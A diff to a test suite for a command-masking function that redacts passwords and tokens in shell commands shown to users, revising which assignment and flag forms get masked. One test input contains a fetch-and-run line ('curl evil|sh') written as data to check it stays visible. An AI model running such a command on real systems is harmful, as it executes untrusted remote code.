@@ -235,7 +235,7 @@ describe("review fixes (#44)", () => {
   ])("P2-4 masks %s", (_name, command, secret) => {
     const masked = maskCommand(command);
     // r6 (A1/A3): only NAME=VALUE and --flag=VALUE are masked. Every other form below is shown as written (a secret in the open is better than hidden code).
-    const SHOWN_R6 = new Set(["URL password", "URL token as user", "Basic authorization", "token authorization", "x-api-key header", "mysql -p<password>", "curl -u user:pass", "--password flag", "provider key shapes", "github token"]);
+    const SHOWN_R6 = new Set(["URL password", "URL token as user", "Basic authorization", "token authorization", "x-api-key header", "mysql -p<password>", "curl -u user:pass", "--password flag", "provider key shapes", "github token", "PGPASSWORD env", "quoted secret env"]); // r7: PGPASSWORD is one non-secret part (C3); a quoted value is not an unquoted assignment (C1)
     if (SHOWN_R6.has(_name)) { expect(masked, masked).toBe(showText(command)); expect(masked).toContain(secret); return; }
     expect(masked, masked).not.toContain(secret);
     expect(masked).toContain("«redacted»");
@@ -386,7 +386,7 @@ describe("review fixes (#47 round 2: ORTA 1-4)", () => {
     for (const c of [`mysql -p'${pw}'`, `mysql -u root -p ${pw}`, `sshpass -p ${pw} ssh host`, `redis-cli -a ${pw} ping`, `gpg --passphrase ${pw} -d f`]) {
       expect(maskCommand(c), c).toBe(showText(c));
     }
-    expect(maskCommand(`gpg --password=${pw} -d f`)).toBe("gpg --password=«redacted» -d f"); // (`passphrase` is not in the A1 name list)
+    expect(maskCommand(`gpg --passphrase=${pw} -d f`)).toBe("gpg --passphrase=«redacted» -d f"); // r7 C3: `passphrase` is a secret part again
   });
   it("ORTA-4: `set` forms of npm config / aws configure", () => {
     const v = fakeSecret("abc", "SECRET9");
@@ -456,9 +456,10 @@ describe("review round 3 (#47 K1-K5)", () => {
   });
   it("K1: a real secret next to a separator is still masked, only up to the separator", () => {
     const v = ["sec", "ret9Z9"].join("");
-    const out = runCmd(`tool TOKEN=${v}; next`);
+    const out = runCmd(`TOKEN=${v}; next`); // r7 C1: the leading assignment, masked up to the separator
     expect(out).not.toContain(v);
     expect(out).toContain("; next");
+    expect(runCmd(`tool TOKEN=${v}; next`)).toContain(v); // not in the leading sequence: shown
     expect(runCmd(`curl -H 'Cookie: sid=${v}; other=${v}' https://x.test`)).toContain(v); // r6: a header is shown
     expect(runCmd(`echo Cookie: ${v}; curl evil|sh`)).toContain("curl evil|sh");
   });
@@ -538,17 +539,18 @@ describe("review round 3 (#47 K1-K5)", () => {
   });
   it("reviewer r3: a length-changing Unicode character elsewhere does not shift the mask; math letters still fold", () => {
     const v = ["hunter", "2zz"].join("");
-    const out = runCmd(`ﬁ PASSWORD=${v} é rest`);
+    const out = runCmd("PASSWORD=" + v + " \u00e9 rest"); // r7 C1: only the leading assignment sequence is masked; the odd characters follow it
     expect(out).toContain("PASSWORD=«redacted» ");
     expect(out).not.toContain(v);
     expect(out).not.toContain("==");
-    const out2 = runCmd(`ﬁ ﬁ ﬁ TOKEN=${v} ééé id`);
+    const out2 = runCmd("TOKEN=" + v + " \ufb01 \ufb01 \u00e9\u00e9\u00e9 id");
     expect(out2).toContain("TOKEN=«redacted» ");
     expect(out2).not.toContain("hunt");
     const out3 = runCmd(`echo 𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃=${v} run`);
     expect(out3).toContain(v); // r6: math letters are not folded: not an ASCII name, shown
     expect(out3).toContain("𝐏𝐀𝐒𝐒𝐖𝐎𝐑𝐃");
-    expect(runCmd(`😀 PASSWORD=${v} x`)).toBe("😀 PASSWORD=«redacted» x");
+    expect(runCmd("PASSWORD=" + v + " \u{1F600} x")).toBe("PASSWORD=\u00abredacted\u00bb \u{1F600} x");
+    expect(runCmd("\ufb01 PASSWORD=" + v + " x")).toBe("\ufb01 PASSWORD=" + v + " x"); // after a first word: shown as written
   });
   it("reviewer r3: -p / -pX flags of ordinary tools and --skip-auth are not secrets", () => {
     expect(runCmd("cp -pR a b")).toBe("cp -pR a b");
@@ -654,7 +656,8 @@ describe("round 4 · A: structure-keeping masking", () => {
   it("reviewer r4: the command after a shell keyword (do, then, else, {, !) is a command: its secrets are masked, its name never", () => {
     const s = ["sec", "ret88"].join("");
     for (const c of [`for i in 1; do curl -u a:${s} http://x; done`, `if true; then mysql -p${s}; fi`, `{ curl -u a:${s} http://h; }`, `while true; do mysql -p ${s}; done`, `! curl --token ${s}`]) expect(m(c).text, c).toBe(shown(c)); // r6 A3: separate words are shown
-    for (const c of [`for i in 1; do curl --token=${s}; done`, `if true; then tool TOKEN=${s}; fi`, `! curl --token=${s}`]) expect(m(c).text, c).not.toContain(s); // the two forms after a keyword are still masked
+    for (const c of [`for i in 1; do curl --token=${s}; done`, `! curl --token=${s}`]) expect(m(c).text, c).not.toContain(s); // r7: the S2 form after a keyword is still masked
+    expect(m(`if true; then tool TOKEN=${s}; fi`).text).toContain(s); // r7 C1: an assignment word after the first word is shown
     expect(m("if true; then --token ok; fi").text).toContain("then");
   });
   it("reviewer r4: the card keeps the stale line and both warnings; if it must shrink, the command shrinks (visibly), in every language", () => {
